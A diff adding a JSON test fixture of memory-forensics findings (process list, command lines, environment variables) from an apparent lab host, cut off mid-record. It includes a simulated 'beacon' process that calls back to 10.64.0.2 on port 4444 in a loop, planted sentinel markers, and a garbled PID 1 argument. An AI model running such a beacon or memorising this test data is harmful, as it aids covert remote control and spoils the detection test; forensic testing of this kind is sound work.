@@ -1,0 +1,6707 @@
+{
+  "schema": "twin-analysis-findings-v1",
+  "fixture_id": "sentinel-1013-e7d0a5d1",
+  "source": "vol3+yara",
+  "generated_utc": "2026-12-30T11:52:35Z",
+  "inputs": {
+    "pslist": {
+      "file": "pslist.txt",
+      "sha256": "1c865cd7e28e23fffb3c83db3265872bb1b61b915e4398b891f93fd978ea297b",
+      "size": 10291
+    },
+    "cmdline": {
+      "file": "psaux.txt",
+      "sha256": "871e6b8520e6104c3b04834b657a84b9f225a26601a59df9c401c12cf4d4b525",
+      "size": 5414
+    },
+    "envars": {
+      "file": "envars.txt",
+      "sha256": "101a712daccf90097ed767816e66c9224855dd3769d924c7f94cfba905d8a339",
+      "size": 29620
+    },
+    "sockstat": {
+      "file": "sockstat.txt",
+      "sha256": "9647af7ef894f9d5951b22b3f11f6742fb77bd2f28b64ad2cc40176fb0e51375",
+      "size": 26703
+    },
+    "bash": {
+      "file": "bash.txt",
+      "sha256": "baa99fb879f4266464c9312fbc1cb28efc5f5a05fbe9455954e0bfbc4bb9f270",
+      "size": 790
+    },
+    "malfind": {
+      "file": "malfind.txt",
+      "sha256": "d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72",
+      "size": 97
+    },
+    "yara": {
+      "file": "yara.txt",
+      "sha256": "18f60e84cfd90c6b80037619fcaae51e82289860cd4ce299a28a8c4556c62b08",
+      "size": 433
+    },
+    "files": {
+      "file": null,
+      "sha256": null,
+      "size": null
+    }
+  },
+  "channels": {
+    "pslist": "ok",
+    "cmdline": "ok",
+    "envars": "ok",
+    "sockstat": "ok",
+    "bash": "ok",
+    "malfind": "ok",
+    "yara": "ok",
+    "files": "missing"
+  },
+  "pslist": [
+    {
+      "pid": 1,
+      "comm": "systemd"
+    },
+    {
+      "pid": 2,
+      "comm": "kthreadd"
+    },
+    {
+      "pid": 3,
+      "comm": "pool_workqueue_"
+    },
+    {
+      "pid": 4,
+      "comm": "kworker/R-kvfre"
+    },
+    {
+      "pid": 5,
+      "comm": "kworker/R-rcu_g"
+    },
+    {
+      "pid": 6,
+      "comm": "kworker/R-sync_"
+    },
+    {
+      "pid": 7,
+      "comm": "kworker/R-slub_"
+    },
+    {
+      "pid": 8,
+      "comm": "kworker/R-netns"
+    },
+    {
+      "pid": 9,
+      "comm": "kworker/R-quota"
+    },
+    {
+      "pid": 11,
+      "comm": "kworker/0:0H"
+    },
+    {
+      "pid": 14,
+      "comm": "kworker/R-mm_pe"
+    },
+    {
+      "pid": 15,
+      "comm": "rcu_tasks_kthre"
+    },
+    {
+      "pid": 16,
+      "comm": "rcu_tasks_rude_"
+    },
+    {
+      "pid": 17,
+      "comm": "rcu_tasks_trace"
+    },
+    {
+      "pid": 18,
+      "comm": "ksoftirqd/0"
+    },
+    {
+      "pid": 19,
+      "comm": "rcu_preempt"
+    },
+    {
+      "pid": 20,
+      "comm": "rcu_exp_par_gp_"
+    },
+    {
+      "pid": 21,
+      "comm": "rcu_exp_gp_kthr"
+    },
+    {
+      "pid": 22,
+      "comm": "migration/0"
+    },
+    {
+      "pid": 23,
+      "comm": "idle_inject/0"
+    },
+    {
+      "pid": 24,
+      "comm": "cpuhp/0"
+    },
+    {
+      "pid": 25,
+      "comm": "cpuhp/1"
+    },
+    {
+      "pid": 26,
+      "comm": "idle_inject/1"
+    },
+    {
+      "pid": 27,
+      "comm": "migration/1"
+    },
+    {
+      "pid": 28,
+      "comm": "ksoftirqd/1"
+    },
+    {
+      "pid": 30,
+      "comm": "kworker/1:0H"
+    },
+    {
+      "pid": 33,
+      "comm": "kdevtmpfs"
+    },
+    {
+      "pid": 34,
+      "comm": "kworker/R-inet_"
+    },
+    {
+      "pid": 35,
+      "comm": "kauditd"
+    },
+    {
+      "pid": 36,
+      "comm": "khungtaskd"
+    },
+    {
+      "pid": 37,
+      "comm": "oom_reaper"
+    },
+    {
+      "pid": 39,
+      "comm": "kworker/R-write"
+    },
+    {
+      "pid": 40,
+      "comm": "kcompactd0"
+    },
+    {
+      "pid": 42,
+      "comm": "ksmd"
+    },
+    {
+      "pid": 43,
+      "comm": "khugepaged"
+    },
+    {
+      "pid": 44,
+      "comm": "kworker/R-kinte"
+    },
+    {
+      "pid": 45,
+      "comm": "kworker/R-kbloc"
+    },
+    {
+      "pid": 46,
+      "comm": "kworker/R-blkcg"
+    },
+    {
+      "pid": 47,
+      "comm": "kworker/R-tpm_d"
+    },
+    {
+      "pid": 48,
+      "comm": "kworker/1:1H"
+    },
+    {
+      "pid": 49,
+      "comm": "kswapd0"
+    },
+    {
+      "pid": 56,
+      "comm": "kworker/R-kthro"
+    },
+    {
+      "pid": 60,
+      "comm": "irq/24-ACPI:Ged"
+    },
+    {
+      "pid": 61,
+      "comm": "kworker/R-acpi_"
+    },
+    {
+      "pid": 62,
+      "comm": "kworker/R-nvme-"
+    },
+    {
+      "pid": 63,
+      "comm": "kworker/R-nvme-"
+    },
+    {
+      "pid": 64,
+      "comm": "kworker/R-nvme-"
+    },
+    {
+      "pid": 65,
+      "comm": "kworker/R-nvme-"
+    },
+    {
+      "pid": 66,
+      "comm": "kworker/R-mld"
+    },
+    {
+      "pid": 67,
+      "comm": "kworker/0:1H"
+    },
+    {
+      "pid": 68,
+      "comm": "kworker/R-ipv6_"
+    },
+    {
+      "pid": 73,
+      "comm": "kworker/R-kstrp"
+    },
+    {
+      "pid": 75,
+      "comm": "kworker/u9:0"
+    },
+    {
+      "pid": 248,
+      "comm": "jbd2/vda1-8"
+    },
+    {
+      "pid": 249,
+      "comm": "kworker/R-ext4-"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd"
+    },
+    {
+      "pid": 372,
+      "comm": "psimon"
+    },
+    {
+      "pid": 390,
+      "comm": "kworker/R-crypt"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind"
+    },
+    {
+      "pid": 771,
+      "comm": "agetty"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr"
+    },
+    {
+      "pid": 784,
+      "comm": "sshd"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)"
+    },
+    {
+      "pid": 10927,
+      "comm": "kworker/R-dio/v"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty"
+    },
+    {
+      "pid": 17033,
+      "comm": "psimon"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep"
+    },
+    {
+      "pid": 17250,
+      "comm": "kworker/u8:2"
+    },
+    {
+      "pid": 19893,
+      "comm": "kworker/u8:3"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep"
+    },
+    {
+      "pid": 20950,
+      "comm": "kworker/u8:0"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep"
+    },
+    {
+      "pid": 21364,
+      "comm": "kworker/0:0"
+    },
+    {
+      "pid": 21884,
+      "comm": "kworker/0:2"
+    },
+    {
+      "pid": 21918,
+      "comm": "kworker/1:2"
+    },
+    {
+      "pid": 22021,
+      "comm": "kworker/1:0"
+    },
+    {
+      "pid": 22058,
+      "comm": "kworker/0:1"
+    },
+    {
+      "pid": 22109,
+      "comm": "kworker/u8:1"
+    },
+    {
+      "pid": 22144,
+      "comm": "kworker/1:1"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d"
+    },
+    {
+      "pid": 24109,
+      "comm": "sshd-session"
+    },
+    {
+      "pid": 24117,
+      "comm": "sshd-session"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap"
+    }
+  ],
+  "cmdline": [
+    {
+      "pid": 1,
+      "comm": "systemd",
+      "args": "0002] # KATAKANA L"
+    },
+    {
+      "pid": 2,
+      "comm": "kthreadd",
+      "args": "[kthreadd]"
+    },
+    {
+      "pid": 3,
+      "comm": "pool_workqueue_",
+      "args": "[pool_workqueue_]"
+    },
+    {
+      "pid": 4,
+      "comm": "kworker/R-kvfre",
+      "args": "[kworker/R-kvfre]"
+    },
+    {
+      "pid": 5,
+      "comm": "kworker/R-rcu_g",
+      "args": "[kworker/R-rcu_g]"
+    },
+    {
+      "pid": 6,
+      "comm": "kworker/R-sync_",
+      "args": "[kworker/R-sync_]"
+    },
+    {
+      "pid": 7,
+      "comm": "kworker/R-slub_",
+      "args": "[kworker/R-slub_]"
+    },
+    {
+      "pid": 8,
+      "comm": "kworker/R-netns",
+      "args": "[kworker/R-netns]"
+    },
+    {
+      "pid": 9,
+      "comm": "kworker/R-quota",
+      "args": "[kworker/R-quota]"
+    },
+    {
+      "pid": 11,
+      "comm": "kworker/0:0H",
+      "args": "[kworker/0:0H]"
+    },
+    {
+      "pid": 14,
+      "comm": "kworker/R-mm_pe",
+      "args": "[kworker/R-mm_pe]"
+    },
+    {
+      "pid": 15,
+      "comm": "rcu_tasks_kthre",
+      "args": "[rcu_tasks_kthre]"
+    },
+    {
+      "pid": 16,
+      "comm": "rcu_tasks_rude_",
+      "args": "[rcu_tasks_rude_]"
+    },
+    {
+      "pid": 17,
+      "comm": "rcu_tasks_trace",
+      "args": "[rcu_tasks_trace]"
+    },
+    {
+      "pid": 18,
+      "comm": "ksoftirqd/0",
+      "args": "[ksoftirqd/0]"
+    },
+    {
+      "pid": 19,
+      "comm": "rcu_preempt",
+      "args": "[rcu_preempt]"
+    },
+    {
+      "pid": 20,
+      "comm": "rcu_exp_par_gp_",
+      "args": "[rcu_exp_par_gp_]"
+    },
+    {
+      "pid": 21,
+      "comm": "rcu_exp_gp_kthr",
+      "args": "[rcu_exp_gp_kthr]"
+    },
+    {
+      "pid": 22,
+      "comm": "migration/0",
+      "args": "[migration/0]"
+    },
+    {
+      "pid": 23,
+      "comm": "idle_inject/0",
+      "args": "[idle_inject/0]"
+    },
+    {
+      "pid": 24,
+      "comm": "cpuhp/0",
+      "args": "[cpuhp/0]"
+    },
+    {
+      "pid": 25,
+      "comm": "cpuhp/1",
+      "args": "[cpuhp/1]"
+    },
+    {
+      "pid": 26,
+      "comm": "idle_inject/1",
+      "args": "[idle_inject/1]"
+    },
+    {
+      "pid": 27,
+      "comm": "migration/1",
+      "args": "[migration/1]"
+    },
+    {
+      "pid": 28,
+      "comm": "ksoftirqd/1",
+      "args": "[ksoftirqd/1]"
+    },
+    {
+      "pid": 30,
+      "comm": "kworker/1:0H",
+      "args": "[kworker/1:0H]"
+    },
+    {
+      "pid": 33,
+      "comm": "kdevtmpfs",
+      "args": "[kdevtmpfs]"
+    },
+    {
+      "pid": 34,
+      "comm": "kworker/R-inet_",
+      "args": "[kworker/R-inet_]"
+    },
+    {
+      "pid": 35,
+      "comm": "kauditd",
+      "args": "[kauditd]"
+    },
+    {
+      "pid": 36,
+      "comm": "khungtaskd",
+      "args": "[khungtaskd]"
+    },
+    {
+      "pid": 37,
+      "comm": "oom_reaper",
+      "args": "[oom_reaper]"
+    },
+    {
+      "pid": 39,
+      "comm": "kworker/R-write",
+      "args": "[kworker/R-write]"
+    },
+    {
+      "pid": 40,
+      "comm": "kcompactd0",
+      "args": "[kcompactd0]"
+    },
+    {
+      "pid": 42,
+      "comm": "ksmd",
+      "args": "[ksmd]"
+    },
+    {
+      "pid": 43,
+      "comm": "khugepaged",
+      "args": "[khugepaged]"
+    },
+    {
+      "pid": 44,
+      "comm": "kworker/R-kinte",
+      "args": "[kworker/R-kinte]"
+    },
+    {
+      "pid": 45,
+      "comm": "kworker/R-kbloc",
+      "args": "[kworker/R-kbloc]"
+    },
+    {
+      "pid": 46,
+      "comm": "kworker/R-blkcg",
+      "args": "[kworker/R-blkcg]"
+    },
+    {
+      "pid": 47,
+      "comm": "kworker/R-tpm_d",
+      "args": "[kworker/R-tpm_d]"
+    },
+    {
+      "pid": 48,
+      "comm": "kworker/1:1H",
+      "args": "[kworker/1:1H]"
+    },
+    {
+      "pid": 49,
+      "comm": "kswapd0",
+      "args": "[kswapd0]"
+    },
+    {
+      "pid": 56,
+      "comm": "kworker/R-kthro",
+      "args": "[kworker/R-kthro]"
+    },
+    {
+      "pid": 60,
+      "comm": "irq/24-ACPI:Ged",
+      "args": "[irq/24-ACPI:Ged]"
+    },
+    {
+      "pid": 61,
+      "comm": "kworker/R-acpi_",
+      "args": "[kworker/R-acpi_]"
+    },
+    {
+      "pid": 62,
+      "comm": "kworker/R-nvme-",
+      "args": "[kworker/R-nvme-]"
+    },
+    {
+      "pid": 63,
+      "comm": "kworker/R-nvme-",
+      "args": "[kworker/R-nvme-]"
+    },
+    {
+      "pid": 64,
+      "comm": "kworker/R-nvme-",
+      "args": "[kworker/R-nvme-]"
+    },
+    {
+      "pid": 65,
+      "comm": "kworker/R-nvme-",
+      "args": "[kworker/R-nvme-]"
+    },
+    {
+      "pid": 66,
+      "comm": "kworker/R-mld",
+      "args": "[kworker/R-mld]"
+    },
+    {
+      "pid": 67,
+      "comm": "kworker/0:1H",
+      "args": "[kworker/0:1H]"
+    },
+    {
+      "pid": 68,
+      "comm": "kworker/R-ipv6_",
+      "args": "[kworker/R-ipv6_]"
+    },
+    {
+      "pid": 73,
+      "comm": "kworker/R-kstrp",
+      "args": "[kworker/R-kstrp]"
+    },
+    {
+      "pid": 75,
+      "comm": "kworker/u9:0",
+      "args": "[kworker/u9:0]"
+    },
+    {
+      "pid": 248,
+      "comm": "jbd2/vda1-8",
+      "args": "[jbd2/vda1-8]"
+    },
+    {
+      "pid": 249,
+      "comm": "kworker/R-ext4-",
+      "args": "[kworker/R-ext4-]"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "/usr/lib/systemd/systemd-journald"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "/usr/lib/systemd/systemd-resolved"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "/usr/lib/systemd/systemd-timesyncd"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "/usr/lib/systemd/systemd-udevd"
+    },
+    {
+      "pid": 372,
+      "comm": "psimon",
+      "args": "[psimon]"
+    },
+    {
+      "pid": 390,
+      "comm": "kworker/R-crypt",
+      "args": "[kworker/R-crypt]"
+    },
+    {
+      "pid": 682,
+      "comm": "systemd-network",
+      "args": "/usr/lib/systemd/systemd-networkd"
+    },
+    {
+      "pid": 741,
+      "comm": "dbus-daemon",
+      "args": "/usr/bin/dbus-daemon --system --address=systemd: --nofork --nopidfile --systemd-activation --syslog-only"
+    },
+    {
+      "pid": 749,
+      "comm": "systemd-logind",
+      "args": "/usr/lib/systemd/systemd-logind"
+    },
+    {
+      "pid": 771,
+      "comm": "agetty",
+      "args": "/sbin/agetty -o -- \\u --noreset --noclear - linux"
+    },
+    {
+      "pid": 777,
+      "comm": "unattended-upgr",
+      "args": "/usr/bin/python3 /usr/share/unattended-upgrades/unattended-upgrade-shutdown --wait-for-signal"
+    },
+    {
+      "pid": 784,
+      "comm": "sshd",
+      "args": "sshd: /usr/sbin/ss"
+    },
+    {
+      "pid": 831,
+      "comm": "systemd",
+      "args": "/usr/lib/systemd/systemd --user"
+    },
+    {
+      "pid": 834,
+      "comm": "(sd-pam)",
+      "args": "(sd-pam)"
+    },
+    {
+      "pid": 10927,
+      "comm": "kworker/R-dio/v",
+      "args": "[kworker/R-dio/v]"
+    },
+    {
+      "pid": 11021,
+      "comm": "mariadbd",
+      "args": "/usr/sbin/mariadbd"
+    },
+    {
+      "pid": 12647,
+      "comm": "htcacheclean",
+      "args": "/usr/bin/htcacheclean -d 120 -p /var/cache/apache2/mod_cache_disk -l 300M -n"
+    },
+    {
+      "pid": 13343,
+      "comm": "apache2",
+      "args": "/usr/sbin/apache2 -k start"
+    },
+    {
+      "pid": 13346,
+      "comm": "apache2",
+      "args": "/usr/sbin/apache2 -k start"
+    },
+    {
+      "pid": 13347,
+      "comm": "apache2",
+      "args": "/usr/sbin/apache2 -k start"
+    },
+    {
+      "pid": 13348,
+      "comm": "apache2",
+      "args": "/usr/sbin/apache2 -k start"
+    },
+    {
+      "pid": 13349,
+      "comm": "apache2",
+      "args": "/usr/sbin/apache2 -k start"
+    },
+    {
+      "pid": 13350,
+      "comm": "apache2",
+      "args": "/usr/sbin/apache2 -k start"
+    },
+    {
+      "pid": 13425,
+      "comm": "tmux: server",
+      "args": "tmux new-session -d -s p1hist bash --norc -i"
+    },
+    {
+      "pid": 13426,
+      "comm": "bash",
+      "args": "bash --norc -i"
+    },
+    {
+      "pid": 13461,
+      "comm": "beacon",
+      "args": "/opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log"
+    },
+    {
+      "pid": 13483,
+      "comm": "sleep",
+      "args": "TWINPROV_efd2ddf023015e7bf1f8e43f6eb5b74c 100000000"
+    },
+    {
+      "pid": 13622,
+      "comm": "sleep",
+      "args": "TWINPROV_5bd2bfbeb9269cbc457c9226e4d24820 100000000"
+    },
+    {
+      "pid": 13708,
+      "comm": "sleep",
+      "args": "TWINPROV_5c71069abcadd1767ee9394e7f17fd53 100000000"
+    },
+    {
+      "pid": 14646,
+      "comm": "sleep",
+      "args": "TWINPROV_19a9bf0aa61430029a7bc89ef57aa51c 100000000"
+    },
+    {
+      "pid": 15080,
+      "comm": "sleep",
+      "args": "TWINPROV_632322e90489eb344befdd12968412c5 100000000"
+    },
+    {
+      "pid": 15484,
+      "comm": "sleep",
+      "args": "TWINPROV_24b11af981f94100f66b07ec33527c63 100000000"
+    },
+    {
+      "pid": 16051,
+      "comm": "sleep",
+      "args": "TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e 100000000"
+    },
+    {
+      "pid": 16434,
+      "comm": "sleep",
+      "args": "TWINPROV_845960ed100194c4c48b7175d4e56e7d 100000000"
+    },
+    {
+      "pid": 16797,
+      "comm": "agetty",
+      "args": "/sbin/agetty -o -- \\u --noreset --noclear --keep-baud 115200,57600,38400,9600 - vt220"
+    },
+    {
+      "pid": 17033,
+      "comm": "psimon",
+      "args": "[psimon]"
+    },
+    {
+      "pid": 17218,
+      "comm": "sleep",
+      "args": "TWINPROV_4f8112ea9a01f693d2adc61f7aab1397 100000000"
+    },
+    {
+      "pid": 17250,
+      "comm": "kworker/u8:2",
+      "args": "[kworker/u8:2]"
+    },
+    {
+      "pid": 19893,
+      "comm": "kworker/u8:3",
+      "args": "[kworker/u8:3]"
+    },
+    {
+      "pid": 19906,
+      "comm": "sleep",
+      "args": "TWINPROV_acb4b023fb3bb5962a6d719336e61625 100000000"
+    },
+    {
+      "pid": 20045,
+      "comm": "sleep",
+      "args": "TWINPROV_27e7a40f592795064553383773bf4ea6 100000000"
+    },
+    {
+      "pid": 20432,
+      "comm": "sleep",
+      "args": "TWINPROV_092bc225d70eb1a8a7ac8bef7ad04050 100000000"
+    },
+    {
+      "pid": 20815,
+      "comm": "sleep",
+      "args": "TWINPROV_9e098efff899287c240728fab6d3e1d9 100000000"
+    },
+    {
+      "pid": 20950,
+      "comm": "kworker/u8:0",
+      "args": "[kworker/u8:0]"
+    },
+    {
+      "pid": 21199,
+      "comm": "sleep",
+      "args": "TWINPROV_d4feb1dbe6be23b23413d57bc6556d30 100000000"
+    },
+    {
+      "pid": 21364,
+      "comm": "kworker/0:0",
+      "args": "[kworker/0:0]"
+    },
+    {
+      "pid": 21884,
+      "comm": "kworker/0:2",
+      "args": "[kworker/0:2]"
+    },
+    {
+      "pid": 21918,
+      "comm": "kworker/1:2",
+      "args": "[kworker/1:2]"
+    },
+    {
+      "pid": 22021,
+      "comm": "kworker/1:0",
+      "args": "[kworker/1:0]"
+    },
+    {
+      "pid": 22058,
+      "comm": "kworker/0:1",
+      "args": "[kworker/0:1]"
+    },
+    {
+      "pid": 22109,
+      "comm": "kworker/u8:1",
+      "args": "[kworker/u8:1]"
+    },
+    {
+      "pid": 22144,
+      "comm": "kworker/1:1",
+      "args": "[kworker/1:1]"
+    },
+    {
+      "pid": 22170,
+      "comm": "sleep",
+      "args": "TWINPROV_e1dd32d3979bfd90e7bf78e2fa599752 100000000"
+    },
+    {
+      "pid": 22270,
+      "comm": "sh",
+      "args": "sh -c sleep 1800 & wait twin-sentinel-cmdline TWIN_SENTINEL_CMDLINE_b02f8573414e0d53c3fd25cd7deb2939"
+    },
+    {
+      "pid": 22271,
+      "comm": "sh",
+      "args": "sh -c sleep 1800 & wait twin-sentinel-env"
+    },
+    {
+      "pid": 22272,
+      "comm": "sleep",
+      "args": "sleep 1800"
+    },
+    {
+      "pid": 22273,
+      "comm": "sleep",
+      "args": "sleep 1800"
+    },
+    {
+      "pid": 22288,
+      "comm": "TWINSENT_4d755d",
+      "args": "python3 /tmp/twinsent_listen.py TWINSENT_4d755d 22193 1800"
+    },
+    {
+      "pid": 24109,
+      "comm": "sshd-session",
+      "args": "sshd-session: twin [priv]"
+    },
+    {
+      "pid": 24117,
+      "comm": "sshd-session",
+      "args": "sshd-session: twin@notty"
+    },
+    {
+      "pid": 24118,
+      "comm": "sudo",
+      "args": "sudo bash -s"
+    },
+    {
+      "pid": 24120,
+      "comm": "bash",
+      "args": "bash -s"
+    },
+    {
+      "pid": 24121,
+      "comm": "twin-memcap",
+      "args": "/tmp/twin-memcap acquire /var/tmp/mem-twin.lime"
+    }
+  ],
+  "envars": [
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "NOTIFY_SOCKET /run/systemd/notify"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "FDSTORE 4224"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "LISTEN_PID 304"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "LISTEN_FDS 3"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "LISTEN_FDNAMES systemd-journald-dev-log.socket:systemd-journald.socket:systemd-journald.socket"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "WATCHDOG_PID 304"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "WATCHDOG_USEC 180000000"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "USER root"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "INVOCATION_ID 8c239b27831b40cdbf629695fca1db99"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "RUNTIME_DIRECTORY /run/systemd/journal"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "CREDENTIALS_DIRECTORY /run/credentials/systemd-journald.service"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "SYSTEMD_EXEC_PID 304"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/systemd-journald.service/memory.pressure"
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 304,
+      "comm": "systemd-journal",
+      "args": "TERM vt220"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "NOTIFY_SOCKET /run/systemd/notify"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "WATCHDOG_PID 356"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "WATCHDOG_USEC 180000000"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "USER systemd-resolve"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "LOGNAME systemd-resolve"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "INVOCATION_ID bd66f50d407446dbba16f9087fe6d224"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "JOURNAL_STREAM 9:1986"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "RUNTIME_DIRECTORY /run/systemd/resolve"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "CREDENTIALS_DIRECTORY /run/credentials/systemd-resolved.service"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "SYSTEMD_EXEC_PID 356"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/systemd-resolved.service/memory.pressure"
+    },
+    {
+      "pid": 356,
+      "comm": "systemd-resolve",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "NOTIFY_SOCKET /run/systemd/notify"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "WATCHDOG_PID 357"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "WATCHDOG_USEC 180000000"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "USER systemd-timesync"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "LOGNAME systemd-timesync"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "INVOCATION_ID bcbea87fe3ca4bf29704bac1640e6a12"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "JOURNAL_STREAM 9:2338"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "RUNTIME_DIRECTORY /run/systemd/timesync"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "STATE_DIRECTORY /var/lib/systemd/timesync"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "SYSTEMD_EXEC_PID 357"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "MEMORY_PRESSURE_WATCH /sys/fs/cgroup/system.slice/systemd-timesyncd.service/memory.pressure"
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "MEMORY_PRESSURE_WRITE c29tZSAyMDAwMDAgMjAwMDAwMAA="
+    },
+    {
+      "pid": 357,
+      "comm": "systemd-timesyn",
+      "args": "SYSTEMD_NSS_RESOLVE_VALIDATE 0"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "LANG C.UTF-8"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "PATH /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "NOTIFY_SOCKET /run/systemd/notify"
+    },
+    {
+      "pid": 370,
+      "comm": "systemd-udevd",
+      "args": "LISTEN_PID 370"
+    },
+    {
+      "pid": 370,
